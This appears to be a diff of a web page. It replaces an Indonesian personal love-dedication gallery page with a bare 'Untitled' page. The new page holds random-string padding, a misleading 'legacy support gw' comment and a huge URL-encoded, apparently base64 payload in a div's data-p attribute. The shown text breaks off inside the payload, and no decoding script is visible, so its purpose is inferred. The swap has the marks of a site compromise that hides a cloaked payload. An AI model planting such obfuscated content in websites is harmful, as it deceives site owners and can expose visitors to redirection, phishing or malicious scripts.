@@ -1,241 +1,134 @@
 <!DOCTYPE html>
-<html lang="id">
+<html>
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Halaman CINTA</title>
-    
-    <!-- Google Fonts -->
-    <link rel="preconnect" href="https://fonts.googleapis.com">
-    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-    <link href="https://fonts.googleapis.com/css2?family=Cormorant+Garamond:wght@500;600&family=Great+Vibes&family=Plus+Jakarta+Sans:wght@400;500;600;700&family=Space+Mono&display=swap" rel="stylesheet">
-    
-    <!-- Menghubungkan ke file CSS -->
-    <link rel="stylesheet" href="style.css">
+<meta http-equiv="Content-Type" content="text/html; charset=utf-8">
+<link rel="icon" href="data:,">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<!-- yTjmPAmVbcwMnturtSnstWGqlOSWJBBeBUbNlJMIdxgJwMnGheDppdQGwRqReIWIRprRNZdvtJWJpNyoDvNOnDujlMgIGwuEFFEQKgIngcfRavkRZcUSakrupharZHkwVLleWUKYpYRrymuGEBqprLFjljfuSBIjmxjiKHtrxhxMIsBchIaGHLsiCruGBQLApqjMqkymXSTWZZYlgikBNFPYUUENDdumvOkdMppLajGkKZPHRMnxNISPFYLSGSgyUgqgcOIRCTKnIXYjPWPKPUukxDcbrSPktsDpLthgZfyIFWrmKhXanGkRcM -->
+<title>Untitled</title>
 </head>
 <body>
-
-    <!-- =====================================
-         BAGIAN 1: HERO (HALAMAN DEPAN)
-         ===================================== -->
-    <header id="top" class="hero">
-        <!-- Tombol Ganti Tema di Pojok Kanan Atas -->
-        <button id="theme-toggle" class="theme-btn" aria-label="Ganti Tema">
-            ☀️ Light Mode
-        </button>
-
-        <!-- Tombol Pemutar Musik di Pojok Kiri Atas -->
-        <button id="music-toggle" class="music-btn" aria-label="Putar Musik">
-            🎵 Putar Musik
-        </button>
-        <audio id="bg-music" loop>
-            <source src="musik.mp3" type="audio/mpeg">
-        </audio>
-
-        <!-- Dua Layer Background untuk Transisi Halus -->
-        <div class="hero-bg dark-bg"></div>
-        <div class="hero-bg light-bg"></div>
-
-        <!-- Bagian Teks Tengah -->
-        <div class="hero-content">
-            <h1 class="couple-name">For' Tasya</h1>
-            <p class="subtitle">Spesial Place</p>
-            <a href="#about-gallery" class="btn-rsvp">EXPLORE GALLERY</a>
-        </div>
-
-        <!-- Bagian Info Sudut Bawah -->
-        <div class="hero-footer">
-            <span class="event-date">GARUT, INDONESIA</span>
-            <span class="event-venue">CINTAKU</span>
-        </div>
-    </header>
-
-    <!-- =====================================
-         BAGIAN 2: PROFIL & GALERI FOTO
-         ===================================== -->
-    <main id="about-gallery" class="portfolio-wrapper">
-        
-        <!-- Kartu Profil Atas -->
-        <section class="profile-banner">
-            <div class="profile-container">
-                <!-- Foto Profil Kiri -->
-                <div class="profile-photo-wrap">
-                    <span class="deco-heart left">♡</span>
-                    <img src="profil.png" alt="Foto Fazriel" class="profile-photo">
-                </div>
-
-                <!-- Teks Perkenalan Tengah -->
-                <div class="profile-info">
-                    <span class="hello-badge">♡ Hello!</span>
-                    <h2 class="intro-title">Tasya<span class="highlight-name">Zwita</span> <span class="title-heart">♡</span></h2>
-                    <p class="intro-desc">
-                        Pesan Buat Tasya.<br>
-                        Jangan pernah merasa sendirian ya, karena selama aku masih di sini, kamu selalu punya seseorang yang siap mendengarkan ceritamu, menemani hari-harimu, dan menyayangimu tanpa harus menjadi sempurna. ❤️
-                    </p>
-                    
-                    <!-- Ikon Sosial Media -->
-                    <div class="social-links">
-                        <a href="https://github.com/fazriel2247" target="_blank" aria-label="GitHub" class="social-icon">
-                            <svg viewBox="0 0 24 24" width="20" height="20" fill="currentColor"><path d="M12 0C5.37 0 0 5.37 0 12c0 5.31 3.435 9.795 8.205 11.385.6.105.825-.255.825-.57 0-.285-.015-1.23-.015-2.235-3.015.555-3.795-.735-4.035-1.41-.135-.345-.72-1.41-1.23-1.695-.42-.225-1.02-.78-.015-.795.945-.015 1.62.87 1.845 1.23 1.08 1.815 2.805 1.305 3.495.99.105-.78.42-1.305.765-1.605-2.67-.3-5.46-1.335-5.46-5.925 0-1.305.465-2.385 1.23-3.225-.12-.3-.54-1.53.12-3.18 0 0 1.005-.315 3.3 1.23.96-.27 1.98-.405 3-.405s2.04.135 3 .405c2.295-1.56 3.3-1.23 3.3-1.23.66 1.65.24 2.88.12 3.18.765.84 1.23 1.905 1.23 3.225 0 4.605-2.805 5.625-5.475 5.925.435.375.81 1.095.81 2.22 0 1.605-.015 2.895-.015 3.3 0 .315.225.69.825.57A12.02 12.02 0 0024 12c0-6.63-5.37-12-12-12z"/></svg>
-                        </a>
-                        <a href="#" target="_blank" aria-label="Instagram" class="social-icon">
-                            <svg viewBox="0 0 24 24" width="20" height="20" fill="none" stroke="currentColor" stroke-width="2"><rect x="2" y="2" width="20" height="20" rx="5" ry="5"></rect><path d="M16 11.37A4 4 0 1 1 12.63 8 4 4 0 0 1 16 11.37z"></path><line x1="17.5" y1="6.5" x2="17.51" y2="6.5"></line></svg>
-                        </a>
-                        <a href="#" target="_blank" aria-label="YouTube" class="social-icon">
-                            <svg viewBox="0 0 24 24" width="20" height="20" fill="currentColor"><path d="M23.498 6.186a3.016 3.016 0 0 0-2.122-2.136C19.505 3.545 12 3.545 12 3.545s-7.505 0-9.377.505A3.017 3.017 0 0 0 .502 6.186C0 8.07 0 12 0 12s0 3.93.502 5.814a3.016 3.016 0 0 0 2.122 2.136c1.871.505 9.376.505 9.376.505s7.505 0 9.377-.505a3.015 3.015 0 0 0 2.122-2.136C24 15.93 24 12 24 12s0-3.93-.502-5.814zM9.545 15.568V8.432L15.818 12l-6.273 3.568z"/></svg>
-                        </a>
-                    </div>
-                </div>
-
-                <!-- Catatan Kecil di Kanan -->
-                <div class="profile-note">
-                    <span>Thanks for visiting! :)</span>
-                </div>
-            </div>
-        </section>
-
-        <!-- Bagian Filter & Grid Galeri Foto -->
-        <section class="gallery-section">
-            <div class="gallery-container">
-                
-                <!-- Baris Filter Kategori & Kolom Pencarian -->
-                <div class="gallery-controls">
-                    <div class="filter-buttons">
-                        <button class="filter-btn active" data-filter="all">All</button>
-                        <button class="filter-btn" data-filter="portrait">Portrait</button>
-                        <button class="filter-btn" data-filter="selfie">Selfie</button>
-                        <button class="filter-btn" data-filter="others">Others</button>
-                    </div>
-
-                    <div class="search-box">
-                        <span class="search-icon">🔍</span>
-                        <input type="text" id="photo-search" placeholder="Search photos...">
-                    </div>
-                </div>
-
-                <!-- Grid Kartu Foto -->
-                <div class="photo-grid" id="photo-grid">
-                    <!-- Foto 1 -->
-                    <div class="photo-card tall" data-category="portrait" data-title="portrait outdoor">
-                        <img src="foto1.png" alt="Portrait 1">
-                        <button class="like-btn" aria-label="Suka">♡</button>
-                    </div>
-
-                    <!-- Foto 2 -->
-                    <div class="photo-card tall" data-category="selfie" data-title="selfie casual">
-                        <img src="foto2.png" alt="Selfie 1">
-                        <button class="like-btn" aria-label="Suka">♡</button>
-                    </div>
-
-                    <!-- Foto 3 -->
-                    <div class="photo-card tall" data-category="portrait" data-title="portrait aesthetic">
-                        <img src="foto3.png" alt="Portrait 2">
-                        <button class="like-btn" aria-label="Suka">♡</button>
-                    </div>
-
-                    <!-- Kolom Kanan (2 Foto Bertumpuk seperti Referensi) -->
-                    <div class="photo-stack">
-                        <div class="photo-card short" data-category="selfie" data-title="selfie close up">
-                            <img src="foto4.png" alt="Selfie 2">
-                            <button class="like-btn" aria-label="Suka">♡</button>
-                        </div>
-                        <div class="photo-card short" data-category="others" data-title="others moment">
-                            <img src="foto5.png" alt="Others 1">
-                            <button class="like-btn" aria-label="Suka">♡</button>
-                        </div>
-                    </div>
-                </div>
-
-            </div>
-        </section>
-
-        <!-- Tombol Kembali ke Atas di Pojok Kiri Bawah -->
-        <a href="#top" class="scroll-top-btn" aria-label="Kembali ke Atas">↑</a>
-    </main>
-
-    <!-- =====================================
-         SCRIPT PENGGERAK (TEMA, MUSIK, GALERI)
-         ===================================== -->
-    <script>
-        // 1. Penggerak Tombol Ganti Tema (Dark / Light Mode)
-        const themeBtn = document.getElementById('theme-toggle');
-        const body = document.body;
-
-        themeBtn.addEventListener('click', () => {
-            body.classList.toggle('light-mode');
-
-            if (body.classList.contains('light-mode')) {
-                themeBtn.innerHTML = '🌙 Dark Mode';
-            } else {
-                themeBtn.innerHTML = '☀️ Light Mode';
+<!-- legacy support gw -->
+<div id="fQw2ww0" data-p="wHjC8UZeWwhJw0njL3T7CeT%2Fas0Og%2BMVoGViStuNJq6YONL%2FCF5KHUGGHLUmebdo%2BqkUnArG7hDwCH9Igo5h%2Bp15xfZEWFEdWN4D4jZ%2B6Dv6qRSAQp%2FiEbpjfwbfjmGz3i%2FP%2B1JaTQpYwQH0LXaxZrbjI4IVyusApj87DciKZ%2BvRLs%2F6UUIOWEWNSOMreakuq%2FR%2FzAeevlbwCH9Igo5h%2Bp15yP9ITx9aWItE%2Bic1pmy0%2BGyCQsDgGrpnMRyDwSe%2BnmnCrxYIAhFI3gPjITr7Cfi3Is0H1%2B5UoGMyDYPBYOuPOtT3VV5LF0LBAfQtdrFmtuMjgiOD6RutdywN2sN364gs1r5VS0wdQMNW%2FjZw5WL4%2F2vNA82iF6ZnPAPbhyTtkzTL%2F0tOAgpJj0T2MX3rIeadPoBe1%2BYAomd%2FDN%2BXZaOIZITuRE1HLEWXTfJgJotmuuJywULgwz3u4N%2F8npBh7Ykrw75WT1YNXN8O4ytsqWbmnT6AXtDsBqdyK1a0wySu3C3U5wVRKFgMwwG3Ym6kcfjjPp1Cz%2BAXr24MHNGRZemZd8H7UWNWHUHLBvk6K%2Bh3sPJzxUWKtH7uIn9InsNg4Z8sy%2FtLXgwcQ4BU%2Bid2sUa08nPFDNehEK92Phvblyr6lDzL%2BwUXAgwM3hyqYj%2Bpar%2F%2FaodCnK9Toms4AMrEJLTcfsL%2FV0EFQybDAbdiZeVgueN9yEKL0F3ueVVInsMkrtw9yf1QR0cWWM1F%2BCFtqGa241vMB87qGrosOwnKgnfriHfS9kBHR1gRwwbzI2quJOOdPoBCg%2FJ%2B7iJjR82AdueMLZiUBQoeC1iaTfJ8EuUj%2BLd21A%2FPrw%2FEIn9InsMko9E0yfBKEFcRAY5O%2BS1rtWK78jLzJO7gGqEvDQ3ZlmjvjnWE3URZQRlIikC3AXehZvq7POoH180Gr2sxG56ua%2BCTe4rdSkRRF0CCUrsvd6tsq%2Bd%2FwweYhVTuIn9Ins4p650qw6RGX0ART85D8jhxoHHwuSySTo25ReIsbF6S0i219nmGvgUKAlUBgUatYSinM7ymLZtog69U7iJ%2FRZOBY6ObNcnpHwkTTR2CE%2FZ5EuUj%2BLc%2BgE%2BO%2FxWgZzNSndI2v8hoxaUvCgJYDMMBum9opG29%2BzPTDcX7TrxlPQmW0TG70GuTqwkYF00AzRGmcDH%2BCfi3PoBCg6JZp2wsDcrZJ76eacKvFhEoWAzDAbdiNehht%2BV6xRCZrEavMDlb3NgOrtx5hr4FBw8aQ5FF8jA19zn7pH%2BUU5a%2FT8Qif0iewySj0S3D5lEQAR0ahkDxcCPPI%2Fi3PoBCjqIAq3orRYzZJ7fOYMX%2FRxEoWAzDAbdiNeh3ve9qjVGZrEKrNWlQj9gOrtx5hr4FBw8URY1KrWEtpGLo8XibaIOvVO4if0WThHbrmTecvREbQEoZghqdYjjlI%2Fi3M40F0eoRoC83AYTAM%2BuZbp6pHiACWAzDAbdvNaJxvfJwjQDEtQapYD5AjdYov89tiqsRBgxJHMoanWI45SP4tzONBdHqEaAvPQyEkWPsnXGVqwkbEUwA1hW7bCz1KuOdPoBCg69U4y8%2BBdyGdrTfPZSnHBgQQybDAbdiOOUu9fZzwgfRohapOC0P3IIsv8Ruiq8XEg5BAM0Qp2sjzyP4tz6AQo6iFrt2KwfQ2Se%2FnmjArBwRKFgMwwG3YjXoYa3jas8Mjucd9CFtUIyGN%2B%2FHU4a%2BBQoCWAHOSfg0fbc5qvB8wUqRukHiMGpdktExu9B3lq0QAxlyDMMBt2I46C6%2B%2BH3VEZn9E6xjd1GOzzW4zHWUqxAGDEgfyhqdYjjlI%2Fi3M40OyuEf42A7UsyEZu%2FUYJayFBwSVB7WFLtsLPIq450%2BgEKDr1TjLzINzYs%2B%2FJs7x7YUGRtUHdcZu3Mt%2FS%2F2pyyVS5iFVO4if0iezinpkDbRs0QQAUpN1ECjdCPPI%2Fi3PoBCjqITom0oRdzZJ7yebMD6FREoWAzDAbdiNehktPhpjQ3TtVr%2FMGRinsMkrtx5i7NWQkMcQ5Qbp2Ir9XOgtyeQEtuvBqlgPkCOzzSizHWIqwwGAkgM0wGnYi61e%2FjlecIDi71B%2By5tXYvPNrvJdYiuFRILVAyKT%2BQnbOUz%2BKZu2EKTrwapYD5AjNYxos5sk7IXHxdUAtMQoWsjzyP4tz6AQo6iFq9hNAzMjHS0jj7E%2Fw0bDkwA2g25dSzsONK3PoBCg68XoW4wGpOQZ%2BaZNMOkQUtQExfpAbdiOLgJ%2BLc%2BgArX4hiVZj4c385w5pk0w6MHRksfRJcDymJjzyP4tz6AQo6iFqk4fA6KhTLonWKsvgUKAlgMzgz1JTWib7fgJIMHmuoSqDtkYp7DJK7ceYuzVUtMHUDZAvEkfqNlvqwUgEKDr1TuL3IY341h4tEqyfhREFAfToIJpHM09jb0oy6MTJO%2BRuc5VUiewySu3HSL90tZRwwWwEejJC6jYuOdPoBCg69U4y89B8yHYfzGesKuQR1GHRfpAbdiOOUj9bp8zxDH6gbjMGVL34Vmtp9onZQFCgJYDMMMujZ9vXfitC%2FGUJC9TPUIf0iewySu0XTS%2B11eD0oWwBSudCvzZuOdPoBCg69U4y8rDcaXKb3Gep6vHUgbQBfpAbdiOOUj9bpyyQzItVf%2BO2lR2oI%2FhNx5hr4FCg9VS5FE8iwi5jK5oHiTVZiFVO4if0iezinpjjzD8AhCS0IP0kCgJCvyONK3PoBCg69Z42UtDduNKeybY9T5R0sKShrPEKV1NPA29LkumEuYhVTuIn9Ins4p6Y48w%2FAISEZCXoRD9moq8y%2FppSmMV5ajWv0ydlO0wySu3HmGswhLTxpJkRu0e3nzNOinJapCg69U7iJyRd%2BOZuuOdMT5H1hFGk3LEKJ2NPQz67sujEyTt131CH9InsMkrtF0xOtRXk0WFsBHoyQuo2LjnT6AQoOvVOMvPR3Kl2vg0THPpAZPRx4dhRWsSDjlI%2Fi3Po1Py%2BACq3BlGtmBZabPaIqtEAYWSADNEaR3Mf4J%2BLc%2BgEKDolmobTwdzdl26Z44jqcJGxJNANEQr2429TXxrBSAQoOvVO4vcgTXjW%2Bjnj2c7EJIQ1AVzxCndzT3MuC7MJRXirR%2B7iJ%2FSJ7DKaORPNX2H1hFGk3LEqZuK%2FAv7KcyjlKXul31CH9InsMkrtF0wfJKXQ8ZFsAT8yMs8WbjnT6AQoOvVOMvOATRlCnsxnqTqkRPRB4X6QG3YjjlI%2FW6ecwN1KIbvjhxWYzYDq7ceYa%2BBQcPC0SCRfg1IvUj6qNu2EKUvwS2Ii0P3IIsvc11lasJHhJUAtIQvm449SPoty6AVNP3VLxlPQmW0TG70GuTqwkYF00AzRKjazTlarbke9RCk69Fvnp%2FWJ6RY%2BydcZSrEAYQTRnPE6J3NOs07b4lqkKDr1TuInJF3IJn5Zgrye4fWEUaTcsSpm4r8C%2FspzKOUZumT8Qif0iewyTtkzXJ7AhZQRBJjkStLnGia6ysFIBCg68JxCJ%2FSJ7JKKTGY8T7Q0VQHQDJG60jfrFmqrdlgADM91m9ayUB0IQ%2B7JMrwvtXB0AXVNgB6kg45SP4%2F2rNDo%2FtG6p7fxOejmX8mzDIpBURAgUmwwG3YnqqZ6G3ZapCg69U7iIyAdDObOuVPs7qHxsSSFqLGrcvcasusPJ3xwrXtUX%2BMiwe1tgk6pUq1vJEUxgfXopFrGJoqWK78jPJFsbiB%2FRhOgbKhna19nmGvgUKAghNh0X%2BLH%2F%2FMe7nZptCzuYa43U2DMqLPrjEadbmHgpAGU%2BIRuUtbatn4uF%2F0kqOohapK2RI3Yxo4Y5j0P9XAg9VWIZZ42sjzyP4tz6AQsXgGrovOQnTimj3xnTH7lVGR1VfmlLjJ3XpQbT%2BcMsvwuwnt3ErDdOla%2BCIdYTNQE1NHQy2aLVua6Rtq7ptxRDK6U%2FEIn9InsMk6JM30rNWQ1gdFtIS5zoj5W%2Bx%2BXuNCsbmE6Z2ZVmQ1j%2Bu0S7D%2FE5DVlVKjE%2Fjb2uobLfjdskMxLUVoHY2CdKKZf2ZPZ2%2BQ0VMDAGQWPk2cKBwseQkzg3N6k%2FEIn9Inp4Ortx5hv8FUQIbQ49O5XhupHHwujPMC83kXfUiKw3GlynqmTrJ7EReSxdC2U%2F4LH3%2BI6WdPoBCg%2B5Opm0pDczDf66IPN7qCE5HG0ORQOMrd6s5rfl6xRDP5hqrOX8VtMMkrtw70%2BpRRUxYV8NH%2BCxs%2F2q2%2F3vSC9e0VK1tMwfM2W3glDzU91ERAhpDkUXyMCL1OPj1f8MJxP0bu2w7UtCMauvHecXrV1lNChaTTv4sbKBx47djqkKDr1Ssdysc0Y0%2B6pUqx%2FxJT0ZYV8NC4jBrqnHi%2BXHUT8LjGKF1OgyFw2v%2BnTrP6lwQDEwXw1ydYjjlI7riatQNzaMV7nl%2FRcmGZuWVLYvqRFoPEEWESfsrf6139fRxzA3RtQC8YzEbzoJ265Itnb5YIAJYDMND4jZsqm3i8XHDF9CiAqdxNgrShijvxj%2FJ%2FVBZDw5FkEj1Ln3lePj4a9QOyuER9DAvEJ6Qa%2BKVPYboRFgKVQGPSPkpMf4jt%2BJqzAvN6lmhZDkb25c%2Buowhnb5YIAJYDMN6%2Fyt8oWa2yj7bQsfmB75uPhGEjWvgmXmH90haTQpYgk%2FjeTi4Cfi3PoBYmfwRomc8HNeMaq6HecT%2FRkFFCkOWT%2FN4e6pvt%2BUzzQvbpx2gIiwa2YEoroo41LYIB04RQogIt3Ag4C%2F442zBDND%2FFbxnMRyX2CTz9lOGvgUKDBFPjAHsYm%2BsZ6z%2FJJFV0%2FdP7mo6AdmLcLTNbtbmHgpEFEmbDOQqaqxts60um0LH5ge%2Bbj4RhIFo4Z8ynb5DQ04UFo1O%2BScj5XCs5XHLB5nsAbxwOgbKoGvikyudvlZeUBdHhgzgK3yxa%2BKmMJhZg%2FwAvG00DZOPbeCZOsfuH1hNDUKHGrcxbLdss%2FIzzAvN6h6hazFSzIxx4JhihuMvCgJYDM1S5zBxsWb47D7QDdDmAKdtMVLfgXfhkCzS%2Bx4KVRFIl0mtciPla73%2BecgWmb9P7m0pDcyFaOGLY873QU5HFhfDXJ1IOOUj%2BLlt1APE6lS1Ii8HzYpw55M3nPhMUkccF8NI%2BTF9sTnorD7aT8rhEKt6ZUWP2CThijzU%2BElFVUJEikXzJ3b%2BI6j4d84Wxv1Zq3Q6BsqQPuCTN8OlBUhDG0eEU%2Fg3dqE5qvZ6yQPPohO8YzsB241wppk1yvdVWUdYTZcBonI95TfosjKAFML9XOMvPQ%2BThGjhi3CGrgkKVBleywy6IH%2FsI%2B%2BlO4lZg%2FJ%2B7iJ%2FSJCQcO%2BbPIvzQFlKWFfDUfgxcbFqt%2FkkwQDQ4Bi7djpTnopq%2FZktnK4eCkAZT4hG5S1tq2f1%2FnPBBca1GKdsOgnMzmP8nT3P%2B0teCg5NkQm6b3WgcLC%2BPpES26MAvGMxG86CduuSLYavVVILVECKT%2FIjauhkqvZ6yQfN%2B1z3MjsN2c9y745xi7NIT1EQBcMQ5zo0sXG5%2BW3QA9HqGroibhjGyj%2BunjjF9UJYTQ1ChwzkK2KgOeyvbthCl7cEtjl%2FBd%2BQb6OVNMf5QBBQGUiKQPtvf7divP57zhaL6hiiay8b28Nl%2Btw6w%2FBRT1BUD9MRp2Iq9Sb042zBDND%2FFbxnMRye1DGr1WKG4y8KAlgMzVLjI3%2BgLr%2F7cddC2K8EoXE2HNeMarSdO9XxSV9WHRfDVv4mbK057aUu0BqYrxyrazgAytkxvMwp3qUFSE0KSIZTujB5oWqt5CSVUoa0VKhrMxzbkT7skCzUth0fUgAF2AH4MnmmaqzuJNYD0adZ42UzB8nOa%2F7VYob%2FS0NPGViKTvl4fLdqvuM%2BkVrQrxGvcTpF140p4YkthvdLTEsWRZdEtyN0sWaq%2BX%2FUB5ivCcQif0iezXf6nT7Ds0JGTQ8BzkC3OTinYrv8edIN1uEQ9HQ%2BGpbOKemQNtGzRAMZWFiMUa1wPf4jtPJ41FjA7hitKmpYm8Mprsptlu5dAxlYUekBt2I463Cs9nnFT8TjG7kvcgqemCTsnTrN%2BVdFVxZI2Vf2MDDoLr%2F7cddPwaZP7nA2D9aXPu2dNcW2EBoHWAHDF6dyaL0q47d8zxbX4Bn0L25am9gk75Iwy%2F9RQ00WAYdE%2ByNh%2Fy7h5CWAH6mFVO4if0bJkWX%2B3CKG6UxOVhAWjkj5ai7xM6jvMpFSk6pd9SI%2BBteOZfqVNsikTEQCVhnWUrchbadqu7p8xRjK6gbmLG1EkNsooM51l7cFSE0MRNgB6kg45SP4uWrPEoP0VKprLBjSgn20mjXD5h4KQxRFhE%2B6K2ygbqutfcUM1%2BoG9SI4Cc7ZPP6EYobzRFhFEULZEbdwaL0j6aVu2FmD6RugdnIb15lhtM1r1uYeCkEXQIxTrTR5tyv1umrFGteiRuc5fxW0wySu3HfS8VUHThdLjAHsYnyscKj7f9lYxP0dqjl%2FGNKCZ%2BvRMNL7SFkYG0mNVfIwI%2BV0sfNqyFiRvQS2OX8A24pj5ohjlKxVUhlYSo9E729rrXGx%2BXWaUpivFqFwOw3M2TX%2BhHnV8UlDRlhaglO%2FbzWnbKrze9JLmK8WoXA7DczOdu%2BYMNPtHxxSABfDQ%2FYhc6Jxt%2BJwxFjV7gbmL3IY341h4tVihv1KRk0KFpVA5Wo16He972qNUIq0VLMIf0iewyr6kymL8kpNTVgCikL4YmPldLHzashYkrsEtjl%2FANuKY%2BaIY5eqVVIZWFHpAbdiOOt3t%2BczzgPO6lS1IjwH0ox2tIo41LYIB1YdVJcIrGJ%2Bqm2sumnFC8TnAPQ0b1iFw3mE3HmGvgteTQgBkE32MXDlePj0ccwN0bUCr3B3RZOXYfaIdJW3HgpPGV6ESPl4KOUwqO8lgB%2Bpr1TuInEc0ZMp%2FYk7huUFXUoRWIYM5DJ5pmbi%2BXHXEML%2FT%2B5%2FVUiewySgiDbWs1ZaQxtJkQHsYnWkcb%2F%2BcI0OxukA9GMqHNHYJPP2eYa%2BBQRRD0WXQv9iY%2BVnseRuzAPatRO8aztTnpNo7588i%2FdRT08LFoBE%2BTZ9tzj44HfEFsu1R%2F5yJ1Oei2HnmzHSpBYaUgAXw0P4MHygceKmbthC0OAYp2Z%2FHt%2BRLKPRO8nsQU9QURfDQ%2FgwfKBx9eV%2FxAvW%2FE75cidTnoFl7Zc%2B1PFQREZCWoJTv281tWK28nKJWYPsG6JtLVLIgnam0XTS%2B11eD0oF2AHjMHmrcLHjd88Mmewbom0tSJDSMv3cL8fsDQcPHU2QRL5ueqpxvPJsjQHM4xu8InFZiJAk%2BJ0rjrMIT0MLScoN9SN7rmSq%2BGvOBoOhRfhxfx7fkSyj0TzH7UADDgxegk%2FkJHe3bvi5L5YRg%2FkVvCpyRduCd%2BvVYobjLwoCWAzNUuArbKZr4v9x1gfRrw%2FuYTAE0ZE%2B%2BJ0rjrMIXkcAWMoatyB3t2e95TPDDc%2FgBvR0PhqWzinskyvC%2B1cHEFEXw0P2IXOicbficMRY1e4G5i9yCsuXcOGSdM73DBECDF6CT%2BQkd7du4uNswQzQ4xW6ZwZAk9J09tVihuMvCgJYDM1S4Ctspmvi9n3UC9XqVLUiKxrfjXfokyvLpFZJQxRJyw%2BudzH%2BI6WdPoBCg6EHuWsrC9bDKuefNoblBV1LHFiLG6Z2aL04%2BP97yQXL%2B07%2FNi8QhcN5hNx5hr5NXk8Ud4dA4yM1sWu9%2BnudQMfuBqUgAkiQimfh0TTJ8UsKWVhIilLnLnm8Obb4cMVZg%2FJ%2B7iJ%2FSNaXaeKnPcfqRAdWEEmORKpgdKxksOM8%2FUKN5hehLywd0MN%2Frpgw1e5JS1tCQoxP8nk4uAnStz6AQo3sFbxmfxOegWv8mDzUpBRaWlhfjE3%2BJjizYqq%2FM40AzP0Qq3ByWpfYJOyTK8L7VwdQGUiKVOR4KfFzoKw%2BwgPA5BO8bSoG2tly745xi7NVS0wdQMoaty1uoHG%2B%2B3HXWMvmEKpnMVOegWv20SrO%2F0FFVUJaglO%2FbzW2a7nzcddLmK8JxCJ%2FSJ7NZ%2B%2BOPYv2QEtGWFfDRf4xaKlioa14zAfbtFSvbjYP0M5t%2Bpk01aRGT0wMSZEatyV5tTnpp27YWYPnEadlNxyE1jb%2BhGKG7kRORhFChBunYirxc6CsPsIN0esRvC89B8qXa%2BPGaNbmBVlNFEWHAeEjau0u9fVx0gbG%2FV31Ij0J3Yhj%2FJMsyPofXEMKBM4M5yN2oG%2F15HHGFoq0VLMIf0iewyrtnSvCs01PQxwMzUj0LTi%2BI6%2F%2BetQKmb5BvnpkSNaGbemULZyvEFpaQwyATvstav91ueU2jU%2FX6gy6L21BhcN5hNx5hr4LSUMKSM5J8iN85XCs5XHOBYP0VKhtMRyTkG30mWOXrVVSGVhKjE%2Fjb2%2Bgar%2F%2FappUk79P7n9VSJ7DJKCKPNS%2BXgpPGV6ESPlvdKBlrK1%2F1RbMtFSqaywY0oJ9tJU3yvdLTw8eQIZZrGJ5qWq%2F%2BTPJFsbiB%2FRhOgbKhna13D7H7h8fUgAXw1H2Jnysbb%2BtLdAag7YEtjl%2FCtGRYOuOY5fuXQpRF0CKRbc0ebcr9bp8zxDH6gbnOX8K0ZFg64501P9BQ1cLFtER5zoj5WG59HXHEMz6Gqo4KQnMyymjlTfV%2B1EDGVhPjE34MCKzYqq%2FM40WxvcA4zB2U56Fa%2BCIY5euVVICDk2RCbpvdaptt74lgBXL5gCrLywY34BhtJI20exEWhlYUekBt2I463W95T6OC8DgVLUiKAHal2y0zWjW5h4KSh1FhEnjeCn0c6CsPt1oqa9U7iJxC9%2BRYKOeNsLnBVECCE2HRf4sf%2F8x6udmgFCX%2FwzuMG8Yxtgk8%2FZ5hr4FBEkRT4hE5WJj5Wex5G7MA9q1EqJnJ1OegmjnmzeL91FPTwsWgET5Nn23OPjwf9BYlP8M9SI8B9KMdrSKONS2CAdFCkmGT755OKNstuMz0wvZ6k73cidTnoVr4Ih00ftMTUoMFtURp3k4qWas43vST9D%2FFa1rMQ%2BE0iq6jCGdvlggAlgMww%2FzLWzlePjgd8QWy7VBvnpkSNaGbemULZyrVVIZWEqPRO9va61xsfl1mlKYrxahcDsNzM5275gw0%2B0fHxJdF8ND9iFzonG34nDEWNXuBuYvcg%2FMhmHg1WKG%2FEpSDwtEgkX4NSL1I%2Bi3LoBR0%2FdUuGMtQJPOY%2FyZPMizR00LQwyCT%2F4vebFqt%2FkkwhDG7gCmZ39bzcNh7488i%2FdLB00NWMNI%2BSRxq2qs8iWAH6mvVO4iN1memCTjnSvB90sQGwhUwxG3dGi9OPjxcc4WjvwdtGdlWoqTfLXcNc%2FwQAdKHUWESeN4Kesy4Kw%2Bxg3N%2B1m5ZzYP1pc%2BuMlpnb5JT1YMSZEM5DJ5pmq28CSNTJv%2FDPUiPAfSjHa0ijjUtggHVh1UlwisYmXPI%2Fi3PshTg6EQp29%2FE56Aa%2BKTK5zoRFgKVQGXRO82Nfcq47djqkKDr1TgbjoJ2sN%2FrpE41PlMRBhIDNMBpnRovTj49HHMDdG1Aq9wd0WTl2H2iHSUtx4KRBdClwzkK2KgOemlbthZg%2BIVti8oAdqXbLTIbpbuXRECBSbpAbdiOOop%2BPFyzxWD%2FAC8ay9IlMwOrtx5hrBDRk0PDJgB8ytrtW%2B57iTGDsb3T%2B5jMwHZjSnniDzL7R9JRxZYhlOsYn%2Bkc%2BKnJYAPwv0Tp2xlWJ7TJL%2FKKd6lBVpDHEiKT%2FB4KfVzoLcvkhLbtFSsbS0M25E%2Bv4whhu1KRkscDJVA5Wo16GG35XrFEIq0VKxtLQzbkSn8nT3P61YQGghU2AH1I3uuZKr4a84GmfkVvCpyRdeNd%2BuIcJ2%2BWCACWAzDD%2FEud7Iuq%2BN70ELYrxCncS8E35o%2B6JA83qUFS04RS40M%2FjZ9qHDi9HvOFsb9T%2B5lPhiE23T2x3nL90sHVRFIl0mtciPlZbTyZppTmK8JxCJ%2FSJ7NYuKTLovwUEcCAwyHSOQydKR64vBsyQaYrwSiYzwNk4pw65EqnP1ARFYdXtgB4Ct8sWvipS7QGpivHKtrOADK2Ta%2BjCGdvkNGRwABkEnlK3auOeisPsIN0esRvDhuGMbDd%2BGQMMK%2BU0tQUAHOQ%2FgwfKBx9aU3m0LB4AaqZy1FzIJg54kqnKsVDxlYT4xN%2BDAis2KqvzONFsb3AOMwdlOehWvgiGOf7l0KVBleywy6L3erbPGsPt1og69U7iw5BNGUKf2IPNa%2BVlpDFgyYAfEtdrEuq%2F5kxViSvgS2OX8L0Y9r%2FMYvx%2BwNBw8MSZtVunAx%2FiOv%2F3fUB478BK9hOlLQjHP8nSmdvlggAlgMww%2FxLneyLqvje9BC0PsGoWw4SMXDZ%2BGQNtSkU0tQUAHOVfI6bOw4%2BPFxzhaO%2BBGnZTcchNU0vsd525QFCgJYAoVN%2BDU1tmaot2WAFcrrAKY4blzOmz%2BulDzP%2BU1eGElcmxq3IHmmaL%2FlcdUMx7UCr3B3RZOBa%2FyYPNSzFwMZWEGCU%2FArdv8z%2BK9u2FmD6RirenIb1pFt4JdjlqUFVyhyDMMBt20y5WC3%2BnPBDMevFq9wf0KR6SSu3H